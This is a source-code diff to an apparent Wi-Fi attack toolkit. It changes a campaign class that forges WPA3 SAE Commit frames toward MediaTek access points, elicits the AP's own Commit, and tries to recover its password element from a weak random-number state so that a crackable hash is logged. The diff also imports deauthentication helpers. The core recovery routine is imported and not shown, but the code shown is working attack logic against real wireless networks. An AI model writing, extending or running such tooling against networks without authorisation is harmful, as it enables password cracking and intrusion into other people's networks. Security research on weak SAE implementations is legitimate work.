@@ -9,15 +9,18 @@ import secrets
 from typing import Optional
 
 from wifit3.crack import sae
+from wifit3.crack.sae_recovery import recover_sae_capture
 from wifit3.dot11 import build_deauth, mac_to_str, random_client_mac, status_description, str_to_mac
 from wifit3.dot11.deauth import REASON_DEAUTH_LEAVING
+from wifit3.dot11.ie import SaePwe
 from wifit3.dot11.packet import AuthPacket, BeaconPacket, Packet
 from wifit3.dot11.parser import WlanFrameParser
-from wifit3.dot11.sae import (AUTH_SAE, AUTH_TR_SEQ_SAE_COMMIT, GROUP_P256,
-                              STATUS_ANTI_CLOGGING_TOKEN_REQUIRED, PweMethod, SaeCommit,
+from wifit3.dot11.sae import (AUTH_SAE, AUTH_TR_SEQ_SAE_COMMIT, SaeGroup,
+                              STATUS_ANTI_CLOGGING_TOKEN_REQUIRED, SaeCommitStatus, SaeCommit,
                               anti_clogging_token, build_sae_commit, parse_sae_commit)
 from wifit3.models import AccessPoint
 from wifit3.models.access_point import is_mediatek_sae
+from wifit3.persist.sae_capture import SaeCapture
 from wifit3.wlan.array import WlanArray
 from wifit3.wlan.interface import WlanInterface
 
@@ -55,6 +58,7 @@ class SaeCommitCampaign(Campaign):
         self.bssid_bytes = str_to_mac(ap.bssid)
         self.station_mac: Optional[bytes] = None
         self.commit_key: Optional[str] = None       # ap.sae_commits key of the Commit we elicited
+        self.capture: Optional[SaeCapture] = None   # that Commit with its PWE; None when not crackable
         self.refusal_status: Optional[int] = None   # the status code the AP refused our Commit with
         self._reply: Optional[asyncio.Future[AuthPacket]] = None
 
@@ -67,8 +71,6 @@ class SaeCommitCampaign(Campaign):
         return "● SAEnguine"
 
     def status_headlines(self, vault) -> list[str]:
-        if self.commit_key is not None:
-            return [treelog.on_green("✓ SAE Commit captured"), "[dim]saved to captures/[/dim]"]
         if self.refusal_status is not None:
             return ["[bold red]● No SAE Commit[/bold red]",
                     f"[dim]{status_description(self.refusal_status)}[/dim]"]
@@ -77,9 +79,20 @@ class SaeCommitCampaign(Campaign):
         return ["[bold cyan]● Eliciting an SAE Commit[/bold cyan]",
                 f"[dim]as {self.client_mac}[/dim]"]
 
+    def recover_pwe(self) -> None:
+        """Set ``capture`` to the elicited Commit with its PWE, or None when no weak PRNG state
+        yields its scalar."""
+        if self.commit_key is None:
+            return
+        self.capture = recover_sae_capture(self.ap, self.commit_key)
+        if self.capture is None:
+            self.log(treelog.branch("[bold orange1]No crackable hash[/bold orange1] [dim](PWE)[/dim] in AP's Commit"))
+        else:
+            self.log(treelog.branch("[bold green]Recovered crackable hash[/bold green] [dim](PWE)[/dim] from AP's Commit"))
+
     # ---- Driver -------------------------------------------------------------
 
-    def _generate_commit(self, method: PweMethod) -> SaeCommit:
+    def _generate_commit(self, method: SaeCommitStatus) -> SaeCommit:
         """A fresh random scalar and point, as a client sends: the AP checks the point is on the
         curve, never the password behind it, since we never send the Confirm."""
         scalar = secrets.randbelow(sae.P256_ORDER - 2) + 2
@@ -89,7 +102,7 @@ class SaeCommitCampaign(Campaign):
             if sae.is_quadratic_residue(y_squared):
                 break
         return SaeCommit(sender=self.station_mac, receiver=self.bssid_bytes, method=method,
-                         group=GROUP_P256, scalar=scalar, element_x=element_x,
+                         group=SaeGroup.P256, scalar=scalar, element_x=element_x,
                          element_y=sae.square_root(y_squared))
 
     def _on_frame(self, pkt: Packet) -> None:
@@ -115,18 +128,21 @@ class SaeCommitCampaign(Campaign):
         self.refusal_status = None
         if not is_mediatek_sae(self.ap):
             return
-        method = PweMethod.HUNT_AND_PECK
+        method = SaeCommitStatus.HUNT_AND_PECK
         if self.ap.last_beacon_frame is not None:
             beacon = WlanFrameParser.parse_80211_frame(self.ap.last_beacon_frame, 0)
-            if isinstance(beacon, BeaconPacket) and beacon.elements.sae_h2e_only:
-                method = PweMethod.HASH_TO_ELEMENT
+            if isinstance(beacon, BeaconPacket) and beacon.elements.sae_pwe == SaePwe.HASH_TO_ELEMENT_ONLY:
+                method = SaeCommitStatus.HASH_TO_ELEMENT
 
         lease = self.array.lease(channel=self.ap.channel, bssid=self.bssid_bytes)
         async with lease as iface:
             self.station_mac = lease.active_monitor_mac or random_client_mac()
             iface.register_rx_callback(self._on_frame)
-            self.log(treelog.branch(f"Commit [dim bold]({method.name}, "
-                                    f"as {self.client_mac})[/dim bold]"))
+            if method == SaeCommitStatus.HASH_TO_ELEMENT:
+                method_name = "hash-to-element"
+            else:
+                method_name = "hunting-and-pecking"
+            self.log(treelog.branch(f"Sending Auth ([cyan]{method_name}[/cyan] Commit)…"))
             try:
                 token = b""
                 while not self.stopped:
